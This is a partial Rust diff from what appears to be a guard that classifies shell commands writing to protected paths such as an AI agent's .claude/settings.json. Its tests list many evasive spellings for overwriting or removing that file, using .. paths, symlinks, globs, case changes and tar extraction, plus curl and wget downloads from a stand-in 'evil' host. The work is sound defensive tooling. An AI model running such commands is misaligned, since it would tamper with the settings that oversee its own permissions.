+
+    let mut out = Vec::new();
+    if makes_dirs {
+        // `install -d DIR…` writes no file.
+        return out;
+    }
+    let dest = match (target_dir, positional.len()) {
+        (Some(dir), _) => Some(dir),
+        // `ln TARGET` links into the current directory.
+        (None, 1) if head == "ln" => Some("."),
+        // `find -exec cp {} DIR` arrives here without its `{}`.
+        (None, 1) => Some(positional[0]),
+        (None, _) => positional.pop(),
+    };
+    let unnamed_sources = target_dir.is_some() && positional.is_empty()
+        || (positional.len() == 1 && dest == Some(positional[0]));
+    for src in &positional {
+        if remove_sources && !(unnamed_sources && copied_name(src, remote).is_none()) {
+            out.push(((*src).to_owned(), Reach::Tree));
+        } else if matches!(head, "cp" | "ln") {
+            out.push(((*src).to_owned(), Reach::File));
+        }
+    }
+    let Some(dest) = dest else {
+        return out;
+    };
+    out.push((dest.to_owned(), Reach::File));
+    if onto || unnamed_sources {
+        // `cp -T x DIR`, or `… | xargs cp -t DIR` with sources from stdin.
+        out.push((dest.to_owned(), Reach::Contents));
+    } else if recursive && !remote {
+        out.push((dest.to_owned(), Reach::Renamed));
+    }
+    // `--delete` also removes whatever the source directory lacks.
+    let contents = if delete { Reach::Tree } else { Reach::Contents };
+    for src in positional {
+        let name = if keep_path {
+            // rsync keeps the path after a `/./` marker.
+            let kept = src.rsplit("/./").next().unwrap_or(src);
+            (!matches!(kept, "" | "." | "./") && !is_dynamic(kept)).then_some(kept)
+        } else if head == "rsync" && src.ends_with('/') {
+            None
+        } else {
+            copied_name(src, remote)
+        };
+        out.push(name.map_or_else(
+            || (dest.to_owned(), contents),
+            |name| (format!("{dest}/{name}"), Reach::Copied),
+        ));
+    }
+    out
+}
+
+/// The name `src` keeps when copied into a directory, or `None` when it
+/// is not readable from the command line: decided at run time (`$f`,
+/// `{}` of `find -exec`), any name (`*`), or a directory's contents
+/// (`x/.`).
+fn copied_name(src: &str, remote: bool) -> Option<&str> {
+    let name = src.trim_end_matches('/').rsplit('/').next()?;
+    let name = if remote {
+        name.rsplit(':').next()?
+    } else {
+        name
+    };
+    let unknown = matches!(name, "" | "." | ".." | "*") || is_dynamic(name);
+    (!unknown).then_some(name)
+}
+
+/// Whether part of `name` is decided at run time.
+fn is_dynamic(name: &str) -> bool {
+    name.contains(['$', '`', '(', ')', '{', '}', UNREAD])
+}
+
+/// The parser keeps `{a,b}` as a word next to its expansions `a` `b`. The
+/// shell never passes it, and as the last word it would pose as the
+/// destination.
+fn is_unexpanded_brace_word(word: &str) -> bool {
+    let open = word
+        .match_indices('{')
+        .map(|(i, _)| i)
+        .find(|&i| !word[..i].ends_with('$'));
+    open.and_then(|i| Some(&word[i..i + word[i..].rfind('}')?]))
+        .is_some_and(|body| body.contains(',') || body.contains(".."))
+}
+
+/// The options in `args` up to `--`, as `("o", value)` for each letter of
+/// a short cluster and `("--output", value)` for a long one. The letters
+/// in `short_values` take the rest of the cluster or the next word. A long
+/// option without `=` is paired with the next word, which is not consumed:
+/// whether it is a value is the caller's knowledge. A word like `-C` is no
+/// value: `find -exec tar -xf {} -C DIR` arrives here without its `{}`.
+fn read_options<'a>(args: &'a [String], short_values: &str) -> Vec<(&'a str, Option<&'a str>)> {
+    let mut out = Vec::new();
+    let mut words = args.iter().map(String::as_str).peekable();
+    while let Some(word) = words.next() {
+        if word == "--" {
+            break;
+        }
+        if word.starts_with("--") {
+            out.push(
+                word.split_once('=')
+                    .map_or_else(|| (word, words.peek().copied()), |(n, v)| (n, Some(v))),
+            );
+            continue;
+        }
+        let Some(cluster) = word.strip_prefix('-') else {
+            continue;
+        };
+        for (i, c) in cluster.char_indices() {
+            let (letter, attached) = cluster[i..].split_at(c.len_utf8());
+            if short_values.contains(c) {
+                let value = Some(attached).filter(|v| !v.is_empty());
+                out.push((letter, value.or_else(|| words.next_if(|w| !is_option(w)))));
+                break;
+            }
+            out.push((letter, None));
+        }
+    }
+    out
+}
+
+fn is_option(word: &str) -> bool {
+    word.len() > 1 && word.starts_with('-')
+}
+
+/// Files `sort` and `rsync` write besides their operands.
+fn option_outputs(argv: &crate::facts::shell::Argv) -> Vec<(String, Reach)> {
+    let head = argv.head_basename();
+    let short_values = match head {
+        "sort" => "koStT",
+        "rsync" => RSYNC_SHORT_VALUES,
+        _ => return Vec::new(),
+    };
+    let mut out = Vec::new();
+    for (name, value) in read_options(&argv.args, short_values) {
+        let Some(value) = value else {
+            continue;
+        };
+        let batch = matches!(name, "--write-batch" | "--only-write-batch");
+        let written = match head {
+            "sort" => name == "o" || is_abbreviation(name, "--output"),
+            _ => batch || name == "--log-file",
+        };
+        if written {
+            out.push((value.to_owned(), Reach::File));
+        }
+        if batch {
+            // The script that replays the batch.
+            out.push((format!("{value}.sh"), Reach::File));
+        }
+    }
+    out
+}
+
+/// Whether GNU `getopt_long` may read `name` as the long option `full`.
+fn is_abbreviation(name: &str, full: &str) -> bool {
+    name.len() > 2 && full.starts_with(name)
+}
+
+/// What `tar` writes: the directory it extracts into, or the archive it
+/// creates or changes. A mode ptuf cannot read (`tar $OPTS -C DIR`) counts
+/// as extraction.
+fn tar_targets(argv: &crate::facts::shell::Argv) -> Vec<(String, Reach)> {
+    const SHORT_VALUES: &str = "bfgCFHIKLNTVX";
+    if !matches!(argv.head_basename(), "tar" | "gtar" | "bsdtar") {
+        return Vec::new();
+    }
+    let mut options = Vec::new();
+    let mut words = argv.args.as_slice();
+    // Old style: `tar xfC FILE DIR` names the letters first, then their
+    // values in the same order.
+    if let Some((letters, rest)) = words.split_first()
+        && !letters.starts_with(['-', '$'])
+    {
+        words = rest;
+        for (i, c) in letters.char_indices() {
+            let value = SHORT_VALUES.contains(c).then(|| words.split_first());
+            let value =
+                value
+                    .flatten()
+                    .filter(|(value, _)| !is_option(value))
+                    .map(|(value, rest)| {
+                        words = rest;
+                        value.as_str()
+                    });
+            options.push((&letters[i..i + c.len_utf8()], value));
+        }
+    }
+    options.extend(read_options(words, SHORT_VALUES));
+
+    let is = |name: &str, short: &str, longs: &[&str]| {
+        name == short || longs.iter().any(|long| is_abbreviation(name, long))
+    };
+    let mut out = Vec::new();
+    let mut archives = Vec::new();
+    let mut dir: Option<String> = None;
+    let mut top_level = None;
+    let (mut extracts, mut reads, mut writes) = (false, false, false);
+    let mut prints = false;
+    for (name, value) in options {
+        extracts |= is(name, "x", &["--extract", "--get"]);
+        reads |= is(name, "t", &["--list"]) || is(name, "d", &["--diff", "--compare"]);
+        prints |= is(name, "O", &["--to-stdout"]);
+        writes |= is(name, "c", &["--create"])
+            || is(name, "r", &["--append"])
+            || is(name, "u", &["--update"])
+            || is(name, "A", &["--catenate", "--concatenate"])
+            || name == "--delete";
+        let Some(value) = value else {
+            continue;
+        };
+        if is(name, "C", &["--directory", "--cd"]) {
+            // Each `-C` is relative to the one before.
+            dir = Some(join_dir(dir.as_deref(), value));
+        } else if is(name, "f", &["--file"]) {
+            archives.push(value);
+        } else if is(
+            name,
+            "g",
+            &["--listed-incremental", "--index-file", "--volno-file"],
+        ) {
+            out.push((value.to_owned(), Reach::File));
+        } else if is_abbreviation(name, "--one-top-level") {
+            top_level = Some(value);
+        }
+    }
+    if writes {
+        out.extend(archives.iter().map(|a| ((*a).to_owned(), Reach::File)));
+    }
+    if !prints && (extracts || (dir.is_some() && !reads && !writes)) {
+        let dir = dir.unwrap_or_else(|| ".".to_owned());
+        let into = top_level.map_or_else(|| dir.clone(), |top| join_dir(Some(&dir), top));
+        out.push((into, Reach::Unpacked));
+    }
+    out
+}
+
+/// `next` as seen from `dir`.
+fn join_dir(dir: Option<&str>, next: &str) -> String {
+    match dir {
+        // `has_root` covers `C:/x`. A doubled `/` would start a network
+        // share on Windows.
+        Some(dir) if !next.starts_with(['~', '$']) && !Path::new(next).has_root() => {
+            format!("{}/{next}", dir.trim_end_matches('/'))
+        },
+        _ => next.to_owned(),
+    }
+}
+
+/// The directory `unzip` extracts into, unless it only lists, tests or
+/// prints the archive.
+fn unzip_target(argv: &crate::facts::shell::Argv) -> Option<(String, Reach)> {
+    if argv.head_basename() != "unzip" {
+        return None;
+    }
+    // `unzip` skips `--` and keeps reading options.
+    let options: Vec<_> = argv
+        .args
+        .split(|a| a == "--")
+        .flat_map(|args| read_options(args, "dPOI"))
+        .collect();
+    if options
+        .iter()
+        .any(|(name, _)| matches!(*name, "l" | "t" | "v" | "z" | "Z" | "p" | "c"))
+    {
+        return None;
+    }
+    let dir = options.iter().find(|(name, _)| *name == "d");
+    let dir = dir.and_then(|(_, value)| *value).unwrap_or(".");
+    Some((dir.to_owned(), Reach::Unpacked))
 }
 
 /// Files a downloader writes: `curl -o` / `--output` (and `-O` /
@@ -892,7 +1687,7 @@ fn fetcher_outputs(argv: &crate::facts::shell::Argv) -> Vec<String> {
             ("curl", "--output-dir")
             | ("wget", "-P" | "--directory-prefix")
             | ("aria2c", "-d" | "--dir") => {
-                dir = value();
+                dir = value().filter(|d| !d.is_empty());
             },
             // Attached values (`-oFILE`); the bare flags matched above.
             ("curl", s) if s.starts_with("-o") && !s.starts_with("--") => {
@@ -916,39 +1711,31 @@ fn fetcher_outputs(argv: &crate::facts::shell::Argv) -> Vec<String> {
     files
         .into_iter()
         .filter(|f| f != "-")
-        .map(|f| match &dir {
-            // `has_root`: `/x` is absolute to a shell on Windows too.
-            Some(d) if !Path::new(&f).has_root() => format!("{d}/{f}"),
-            _ => f,
-        })
+        .map(|f| join_dir(dir.as_deref(), &f))
         .collect()
+}
+
+/// `git mv` moves files the way `mv` does.
+fn git_mv_targets(argv: &crate::facts::shell::Argv) -> Vec<(String, Reach)> {
+    match crate::facts::git::subcommand(argv) {
+        Some((index, "mv")) => copy_targets("mv", &argv.args[index + 1..]),
+        _ => Vec::new(),
+    }
 }
 
 /// Pathspec arguments of a git subcommand that overwrites or removes
 /// files: every positional after the subcommand (revisions resolve to
 /// paths that are not protected, so over-collecting is harmless).
 fn git_path_writes(argv: &crate::facts::shell::Argv) -> Vec<&str> {
-    if argv.head_basename() != "git" {
+    let Some((index, sub)) = crate::facts::git::subcommand(argv) else {
         return Vec::new();
-    }
-    let mut words = argv.args.iter().map(String::as_str);
-    // Skip global options (`-C dir`, `-c k=v`) up to the subcommand.
-    let sub = loop {
-        match words.next() {
-            Some("-C" | "-c" | "--git-dir" | "--work-tree" | "--namespace") => {
-                words.next();
-            },
-            Some(a) if a.starts_with('-') => {},
-            Some(a) => break a,
-            None => return Vec::new(),
-        }
     };
     if !GIT_PATH_WRITERS.contains(&sub) {
         return Vec::new();
     }
     let mut out = Vec::new();
     let mut after_dashdash = false;
-    let mut rest = words;
+    let mut rest = argv.args[index + 1..].iter().map(String::as_str);
     while let Some(a) = rest.next() {
         if !after_dashdash {
             if a == "--" {
@@ -1012,22 +1799,23 @@ fn which_lookup(raw: &str) -> Option<&str> {
 }
 
 /// The literal components after the last run-time-decided one (`$X`,
-/// `$(…)`) of `raw`, when at least two remain (`$D/.claude/settings.json`
-/// → `.claude/settings.json`). A lone file name (`$D/config.yaml`) is
-/// too generic to match on.
+/// `$(…)`) of `raw`, with `..` collapsed, when at least two remain
+/// (`$D/.claude/settings.json` → `.claude/settings.json`). A lone file
+/// name (`$D/config.yaml`) is too generic to match on.
 fn literal_tail(raw: &str) -> Option<PathBuf> {
-    if !raw.contains('$') {
+    if !raw.contains(['$', UNREAD]) {
         return None;
     }
-    let comps: Vec<&str> = raw
-        .split('/')
-        .filter(|c| !c.is_empty() && *c != ".")
-        .collect();
+    let comps: Vec<&str> = raw.split('/').collect();
     let last_dynamic = comps
         .iter()
-        .rposition(|c| c.contains(['$', '(', ')', '`']))?;
-    let tail = &comps[last_dynamic + 1..];
-    (tail.len() >= 2).then(|| tail.iter().collect())
+        .rposition(|c| c.contains(['$', '(', ')', '`', UNREAD]))?;
+    let tail: PathBuf = comps[last_dynamic + 1..]
+        .iter()
+        .filter(|c| !c.is_empty())
+        .collect();
+    let tail = crate::facts::path::normalize_components(&tail);
+    (tail.components().count() >= 2).then_some(tail)
 }
 
 /// Component-wise glob match (`*`, `?`, `[…]` within one component).
@@ -1052,9 +1840,10 @@ fn path_glob_matches(pattern: &Path, target: &Path, prefix: bool) -> bool {
 
 /// Shell pattern match of one path component: `*`, `?`, `[set]` /
 /// `[!set]` / `[^set]` with ranges. A leading `.` is not matched by a
-/// wildcard, as in bash without `dotglob`.
+/// wildcard, as in bash without `dotglob`. [`UNREAD`] is a `*` that also
+/// matches a leading `.`: `xargs` pastes text, it does not glob.
 fn fnmatch(pattern: &[u8], text: &[u8]) -> bool {
-    if text.first() == Some(&b'.') && pattern.first() != Some(&b'.') {
+    if text.first() == Some(&b'.') && !matches!(pattern.first(), Some(b'.' | b'\0')) {
         return false;
     }
     fnmatch_from(pattern, text)
@@ -1069,7 +1858,7 @@ fn fnmatch_from(pattern: &[u8], text: &[u8]) -> bool {
     // (pattern index after the last `*`, text index it is retried at)
     let mut star: Option<(usize, usize)> = None;
     while t < text.len() {
-        if pattern.get(p) == Some(&b'*') {
+        if matches!(pattern.get(p), Some(b'*' | b'\0')) {
             p += 1;
             star = Some((p, t));
             continue;
@@ -1086,7 +1875,7 @@ fn fnmatch_from(pattern: &[u8], text: &[u8]) -> bool {
         t = star_t + 1;
         star = Some((star_p, t));
     }
-    pattern[p..].iter().all(|&b| b == b'*')
+    pattern[p..].iter().all(|b| matches!(b, b'*' | b'\0'))
 }
 
 /// When the single-byte pattern element at `p` (`?`, `[set]`, or a
@@ -1119,14 +1908,6 @@ fn match_one(pattern: &[u8], p: usize, c: u8) -> Option<usize> {
         },
         literal => (literal == c).then_some(p + 1),
     }
-}
-
-/// Drop `.` components so `/repo/./.claude/` compares equal to
-/// `/repo/.claude` component-wise.
-fn lexical_normalize(path: &Path) -> PathBuf {
-    path.components()
-        .filter(|c| !matches!(c, std::path::Component::CurDir))
-        .collect()
 }
 
 #[cfg(test)]
@@ -1548,6 +2329,161 @@ mod tests {
     }
 
     #[test]
+    fn dotdot_spellings_of_missing_targets_match() {
+        let p = repo_protected();
+        for cmd in [
+            "tee /repo/.claude/projects/../settings.json",
+            "tee /h/.claude/../.claude/settings.json",
+            "tee .claude/../.claude/settings.json",
+            "cp x sub/../.claude/settings.local.json",
+            "cd .claude/projects && echo {} > ../settings.json",
+            "tee .clau*/projects/../settings.json",
+            "tee $D/.claude/projects/../settings.json",
+            "tee $D/../.claude/settings.json",
+            "mv sub/../.claude /tmp/x",
+            "mv .claude/projects/.. /tmp/x",
+            "cd .clau* && tee settings.json",
+            "tee .[!C]laude/settings.json",
+        ] {
+            assert!(
+                bash_kinds(&p, cmd).contains(&ProtectedKind::ClaudeSettings),
+                "{cmd}"
+            );
+        }
+        for cmd in [
+            "tee .claude/../settings.json",
+            "tee .claude/projects/../notes.md",
+            "tee $D/.claude/../settings.json",
+            "mv sub/../build /tmp/x",
+            // `$DIR/..` is not the repo root.
+            "mv out.tar $DIR/..",
+            "mv out.tar \"$(dirname $X)/..\"",
+        ] {
+            assert!(bash_kinds(&p, cmd).is_empty(), "{cmd}");
+        }
+    }
+
+    #[cfg(unix)]
+    #[test]
+    fn symlinked_spellings_of_missing_targets_match() {
+        use std::os::unix::fs::symlink;
+        let dir = tempfile::TempDir::new().expect("tempdir");
+        let at = |p: &str| dir.path().join(p);
+        std::fs::create_dir_all(at("home/.claude/projects")).expect("mkdir");
+        std::fs::create_dir_all(at("out/deep")).expect("mkdir");
+        symlink(at("home/.claude"), at("alias")).expect("symlink");
+        symlink("home/.claude/settings.json", at("dangling")).expect("symlink");
+        symlink(at("out/deep"), at("home/.claude/elsewhere")).expect("symlink");
+        symlink(at("home"), at("home-link")).expect("symlink");
+        symlink("loop", at("loop")).expect("symlink");
+        symlink(at("home"), at("out/link")).expect("symlink");
+        symlink(at("home/.claude/projects"), at("out/claude-link")).expect("symlink");
+        symlink(at("home/.claude/projects"), at("out/s")).expect("symlink");
+
+        // The protected set sees `$HOME` directly or through a symlink.
+        for home in ["home", "home-link"] {
+            let home = at(home).to_string_lossy().into_owned();
+            let env = MapEnv::new(&[("HOME", home.as_str())]);
+            let p = ProtectedPaths::collect_with_env(None, &Config::default(), &env);
+            for path in [
+                "home/.claude/projects/../settings.json",
+                "home-link/.claude/settings.json",
+                "home-link/.clau*/settings.json",
+                "alias/settings.json",
+                "alias/missing/../settings.json",
+                "missing/../alias/settings.json",
+                "dangling",
+                // Bash's `cd` drops `elsewhere/..` without following it.
+                "home/.claude/elsewhere/../settings.json",
+            ] {
+                let cmd = format!("tee {}", at(path).display());
+                assert!(
+                    bash_kinds(&p, &cmd).contains(&ProtectedKind::ClaudeSettings),
+                    "{cmd}"
+                );
+            }
+            // `cd` drops `link/..` as text, the kernel follows `s/..`;
+            // `cd -P` follows both.
+            for (args, hit) in [
+                ("cd out/link/.. && tee s/../settings.json", true),
+                ("cd out/claude-link/.. && tee settings.json", false),
+                ("cd -P out/claude-link/.. && tee settings.json", true),
+            ] {
+                let cmd = format!("cd {} && {args}", dir.path().display());
+                assert_eq!(!bash_kinds(&p, &cmd).is_empty(), hit, "{cmd}");
+            }
+            for path in ["loop/settings.json", "out/deep/settings.json"] {
+                let cmd = format!("tee {}", at(path).display());
+                assert!(bash_kinds(&p, &cmd).is_empty(), "{cmd}");
+            }
+        }
+    }
+
+    #[cfg(unix)]
+    #[test]
+    fn resolve_physical_follows_as_many_links_as_the_kernel() {
+        let dir = tempfile::TempDir::new().expect("tempdir");
+        let root = canonicalize(dir.path()).expect("canonical");
+        // `l1` -> `l0` -> `missing`, and so on.
+        std::os::unix::fs::symlink("missing", root.join("l0")).expect("symlink");
+        for i in 1..=MAX_SYMLINKS {
+            std::os::unix::fs::symlink(format!("l{}", i - 1), root.join(format!("l{i}")))
+                .expect("symlink");
+        }
+        let last = format!("l{}", MAX_SYMLINKS - 1);
+        assert_eq!(resolve_physical(&root.join(last)), root.join("missing"));
+        let too_long = format!("l{MAX_SYMLINKS}");
+        assert_eq!(resolve_physical(&root.join(too_long)), root.join("l0"));
+    }
+
+    #[test]
+    fn only_dotdot_after_a_dynamic_component_climbs_out_of_it() {
+        for (path, want) in [
+            ("/r/$D/..", true),
+            ("/r/`x`/a/../..", true),
+            ("/r/$D/a", false),
+            ("/r/../$D", false),
+            ("/r/..", false),
+        ] {
+            assert_eq!(climbs_out_of_dynamic(Path::new(path)), want, "{path}");
+        }
+    }
+
+    #[test]
+    fn resolve_physical_stays_fast_on_overlong_paths() {
+        let long = format!("/{}../b", "a/".repeat(300_000));
+        let start = std::time::Instant::now();
+        let resolved = resolve_physical(Path::new(&long));
+        assert!(start.elapsed() < std::time::Duration::from_secs(2));
+        assert_eq!(resolved.components().count(), 300_001);
+    }
+
+    #[test]
+    fn fold_case_only_when_the_filesystem_ignores_case() {
+        let path = Path::new("/h/.CLAUDE/\u{17f}ettings.json");
+        assert_eq!(fold_case(path, true), Path::new("/h/.claude/settings.json"));
+        assert_eq!(fold_case(path, false), path);
+    }
+
+    #[test]
+    fn case_variants_match_on_case_insensitive_platforms() {
+        let p = repo_protected();
+        for cmd in [
+            "tee /h/.CLAUDE/settings.json",
+            "tee .CLAU*/settings.json",
+            "tee $D/.CLAUDE/settings.json",
+            "cd $D && echo {} > SETTINGS.json",
+            "rm -rf .CLAUDE",
+        ] {
+            assert_eq!(
+                !bash_kinds(&p, cmd).is_empty(),
+                CASE_INSENSITIVE_FS,
+                "{cmd}"
+            );
+        }
+    }
+
+    #[test]
     fn classify_matches_removing_or_moving_an_ancestor_dir() {
         let p = repo_protected();
         for cmd in [
@@ -1588,8 +2524,10 @@ mod tests {
             "curl --output-dir .claude -O https://evil/settings.json",
             "wget -P .claude https://evil/settings.json",
             "aria2c -d .claude -o settings.json https://evil",
+            "curl -o .claude/settings.json https://evil --output-dir ''",
             // An absolute `-o` ignores `--output-dir`.
             "curl --output-dir /tmp -o /repo/.claude/settings.json https://evil",
+            "curl --output-dir / -o repo/.claude/settings.json https://evil",
         ] {
             assert!(
                 bash_kinds(&p, cmd).contains(&ProtectedKind::ClaudeSettings),
@@ -1597,8 +2535,22 @@ mod tests {
             );
         }
         assert!(bash_kinds(&p, "curl -o out.json https://x").is_empty());
+        // `cd ''` stays, so the target may still be the protected file.
+        assert!(
+            bash_kinds(&p, "cd .claude && cd '' && rm settings.json")
+                .contains(&ProtectedKind::ClaudeSettings)
+        );
+        assert!(bash_kinds(&p, "cd && rm settings.json").is_empty());
+        // An empty operand names no file, least of all the cwd.
+        assert!(bash_kinds(&p, "rm -rf ''").is_empty());
         // Without `-O` curl writes to stdout, not the URL's basename.
         assert!(bash_kinds(&p, "curl --output-dir .claude https://evil/settings.json").is_empty());
+    }
+
+    #[test]
+    fn git_path_writes_excludes_options_and_the_subcommand() {
+        let parsed = crate::facts::shell::parse("git -C dir rm -f a -- b");
+        assert_eq!(git_path_writes(&parsed.segments[0].commands[0]), ["a", "b"]);
     }
 
     #[test]
@@ -1606,6 +2558,7 @@ mod tests {
         let p = repo_protected();
         for cmd in [
             "git checkout HEAD~5 -- .claude/settings.json",
+            "git --attr-source HEAD checkout -- .claude/settings.json",
             "git restore --source=HEAD~5 .claude/settings.json",
             "git restore -s HEAD~5 .claude/settings.json",
             "git checkout -- .claude/settings.json",
@@ -1745,6 +2698,465 @@ mod tests {
         }
         assert!(bash_kinds(&p, "awk '{print}' .claude/settings.json").is_empty());
         assert!(bash_kinds(&p, "perl -ne 'print' .claude/settings.json").is_empty());
+    }
+
+    #[test]
+    fn classify_matches_file_writers() {
+        let p = repo_protected();
+        for cmd in [
+            "cd .claude && echo {} &>> settings.json",
+            "cd .claude && echo {}>settings.json",
+            "cd .claude && echo {} 1<>settings.json",
+            "dd if=/tmp/x of=.claude/settings.json",
+            "truncate -s0 .claude/settings.json",
+            "touch .claude/settings.json",
+            "unlink .claude/settings.json",
+            "shred -u .claude/settings.json",
+            "chgrp x .claude/settings.json",
+            "touch -r /tmp/x .claude/settings.json",
+            "chmod --reference /tmp/x .claude/settings.json",
+            "chmod -r .claude/settings.json",
+        ] {
+            assert_claude(&p, cmd);
+        }
+        for cmd in [
+            "dd if=.claude/settings.json of=/tmp/x",
+            "truncate -s0 out.log",
+            "touch -r .claude/settings.json x",
+            "touch -cr .claude/settings.json x",
+            "truncate --reference .claude/settings.json x",
+        ] {
+            assert!(bash_kinds(&p, cmd).is_empty(), "{cmd}");
+        }
+    }
+
+    fn assert_claude(p: &ProtectedPaths, cmd: &str) {
+        assert!(
+            bash_kinds(p, cmd).contains(&ProtectedKind::ClaudeSettings),
+            "{cmd}"
+        );
+    }
+
+    #[test]
+    fn classify_matches_copy_destinations() {
+        let p = repo_protected();
+        for cmd in [
+            "install /tmp/x .claude/settings.json",
+            "install /tmp/x .claude/settings.json -m 644",
+            "install /tmp/x .claude/settings.json --mode 644",
+            "install --strip /tmp/x .claude/settings.json",
+            "install -Dm644 /tmp/x .claude/settings.json",
+            "rsync /tmp/x .claude/settings.json",
+            "rsync /tmp/x .claude/settings.json -e ssh",
+            "rsync --backup /tmp/x .claude/settings.json --exclude y",
+            "scp host:/tmp/x .claude/settings.json",
+            "cp -- /tmp/x .claude/settings.json",
+            // Into a directory, under the source's name.
+            "cp /tmp/settings.json .claude/",
+            "cp /tmp/a /tmp/settings.json .claude",
+            "mv /tmp/settings.json .claude",
+            "ln -s /tmp/settings.json .claude",
+            "cd .claude && ln -s /tmp/settings.json",
+            "cd .claude && cp /tmp/settings.json .",
+            "install /tmp/settings.json .claude",
+            "rsync -a /tmp/settings.json .claude/",
+            "scp host:settings.json .claude",
+            "cp /tmp/settings.json $D/.claude",
+            "cp $D/settings.json .claude",
+            "cp -t .claude /tmp/settings.json",
+            "cp -t.claude /tmp/settings.json",
+            "cp -vt .claude /tmp/settings.json",
+            "cp --target-directory=.claude /tmp/settings.json",
+            "mv --target-directory .claude /tmp/settings.json",
+            "cp --target=.claude /tmp/settings.json",
+            "cp /tmp/sett*.json .claude",
+            // A directory merges into the one of the same name.
+            "cp -r /tmp/.claude .",
+            "mv /tmp/.claude /repo",
+            "rsync -a /tmp/.claude .",
+            "cp -r /tmp/.cl* .",
+            "cp --parents .claude/settings.json /repo",
+            "rsync -aR /tmp/x/./.claude/settings.json /repo",
+            "rsync --relative .claude/settings.json /repo",
+            // The written names are not readable: assume the worst.
+            "cp $F .claude",
+            "cp \"$(ls /tmp/a)\" .claude",
+            "cp /tmp/x/* .claude",
+            "cp -r /tmp/x/. .claude",
+            "cp $F .clau*",
+            "cp $F .claude/x/..",
+            "rsync -a /tmp/x/ .claude/",
+            "find /tmp -exec cp {} .claude ';'",
+            "cp ${F,,} .claude",
+            "cp --parents $F .claude",
+            "cd /tmp/x && rsync -aR . /repo/.claude",
+            "cp {/tmp/settings.json,.claude/}",
+            "install /tmp/x .claude/settings.json{.bak,}",
+            "ls /tmp/x | xargs cp -t .claude",
+            "cp -rT /tmp/x .claude",
+            "cp --no-target-directory -r /tmp/x .claude",
+            "mv /tmp/x .claude",
+            "cp -r /tmp/x .claude",
+            "cp --recursive /tmp/x .claude",
+            "cp --archive /tmp/x .claude",
+            // Sources and extraneous files are removed.
+            "mv .claude/settings.json /tmp/",
+            "mv -t /tmp .claude",
+            "mv .claude/* /tmp",
+            "rsync --remove-source-files .claude/settings.json /tmp/",
+        ] {
+            assert_claude(&p, cmd);
+        }
+        for cmd in [
+            "rsync -r --delete /tmp/x/ .",
+            "rsync -r --del /tmp/x/ /repo",
+            "rsync -r --delete-after /tmp/x/ .",
+        ] {
+            assert!(
+                bash_kinds(&p, cmd).contains(&ProtectedKind::Config),
+                "{cmd}"
+            );
+        }
+        for cmd in [
+            "rsync -r --delete /tmp/x .",
+            "install .claude/settings.json /tmp/x",
+            "rsync -a .claude/settings.json host:backup/",
+            "scp .claude/settings.json host:",
+            "rsync -a --delete dist/ host:www/",
+            "rsync -a --delay-updates dist/ .",
+            "install -m 755 a.sh bin/",
+            "install -d .claude",
+            "install --directory -m 755 .claude",
+            "install -dm755 .claude",
+            "cp docs/{a,b}.md .claude/",
+            "cp a.txt .claude/",
+            "cp -t .claude a.txt",
+            "cp /tmp/settings.json /tmp/a .",
+            "cp $F .claude/skills/",
+            "rsync /tmp/x /tmp/y --suffix .claude/settings.json",
+            // Shared directories only match on a protected name.
+            "mv a.txt .",
+            "mv a.txt ..",
+            "cp $F .",
+            "find /tmp -name '*.md' -exec mv {} . ';'",
+            "cp -r tpl/* .",
+            "cp -r tpl/. .",
+            "rsync -a tpl/ /repo/",
+            "cp -r tpl/.github .",
+            "mv a.yml .github/",
+            "cp",
+            "ln",
+        ] {
+            assert!(bash_kinds(&p, cmd).is_empty(), "{cmd}");
+        }
+    }
+
+    #[test]
+    fn classify_matches_output_options() {
+        let p = repo_protected();
+        for cmd in [
+            "sort -o .claude/settings.json /tmp/x",
+            "sort /tmp/x -o.claude/settings.json",
+            "sort -uo .claude/settings.json /tmp/x",
+            "sort -k 1 -t , -o .claude/settings.json /tmp/x",
+            "sort --output=.claude/settings.json /tmp/x",
+            "sort --output .claude/settings.json /tmp/x",
+            "sort --out=.claude/settings.json /tmp/x",
+            "sudo sort -o .claude/settings.json /tmp/x",
+            "rsync --log-file=.claude/settings.json a b",
+            "rsync --log-file .claude/settings.json a b",
+            "rsync --write-batch=.claude/settings.json a b",
+            "rsync --only-write-batch=.claude/settings.json a b",
+        ] {
+            assert_claude(&p, cmd);
+        }
+        for cmd in [
+            "sort .claude/settings.json",
+            "sort -o /tmp/out .claude/settings.json",
+            "sort -t o .claude/settings.json",
+            "sort -- -o .claude/settings.json",
+            "sort --=.claude/settings.json",
+            "sort - .claude/settings.json",
+            "rsync --log-file=/tmp/log a b",
+            "rsync --log-file-format=.claude/settings.json a b",
+            "rsync --backup .claude/ /tmp/b",
+        ] {
+            assert!(bash_kinds(&p, cmd).is_empty(), "{cmd}");
+        }
+    }
+
+    #[test]
+    fn classify_matches_git_mv_destinations() {
+        let p = repo_protected();
+        for cmd in [
+            "git mv sub/settings.json .claude/",
+            "git mv -f sub/settings.json .claude",
+            "git -c a=b mv sub/settings.json .claude",
+            "git mv $F .claude",
+            "git mv evil .claude",
+            "git mv .claude old",
+            "git mv .claude/settings.json old",
+        ] {
+            assert_claude(&p, cmd);
+        }
+        for cmd in ["git mv src lib", "git mv a.txt .", "git log mv .claude"] {
+            assert!(bash_kinds(&p, cmd).is_empty(), "{cmd}");
+        }
+    }
+
+    #[test]
+    fn classify_matches_archive_extraction() {
+        let p = repo_protected();
+        for cmd in [
+            "tar -xf x.tar -C .claude",
+            "tar -C .claude -xzf x.tgz",
+            "tar -xf x.tar -C.claude",
+            "tar xf x.tar -C .claude",
+            "tar xfC x.tar .claude",
+            "tar xfC - .claude",
+            "tar xCf .claude x.tar",
+            "tar --extract --file=x.tar --directory=.claude",
+            "tar --get --file x.tar --directory .claude",
+            "tar -xf x.tar --dir=.claude",
+            "tar -xf x.tar -C / -C repo/.claude",
+            "tar -xf x.tar -C /tmp -C /repo/.claude",
+            "tar -xf x.tar --one-top-level=.claude",
+            "tar -C / -xf x.tar --one-top-level=repo/.claude",
+            "bsdtar -xf x.zip --cd .claude",
+            "gtar -xf x.tar -C .clau*",
+            "cd .claude && tar xf /tmp/x.tar",
+            // The mode is not readable.
+            "tar $OPTS -C .claude",
+            // The archive itself is the output.
+            "tar -cf .claude/settings.json x",
+            "tar cf .claude/settings.json x",
+            "tar --create --file=.claude/settings.json x",
+            "tar -rf .claude/settings.json x",
+            "tar -uf .claude/settings.json x",
+            "tar -Af .claude/settings.json y.tar",
+            "tar --delete --file .claude/settings.json x",
+            "tar -tf x.tar --index-file=.claude/settings.json",
+            "tar -cf x.tar --volno-file=.claude/settings.json x",
+            "tar -xf x.tar --one-top=.claude",
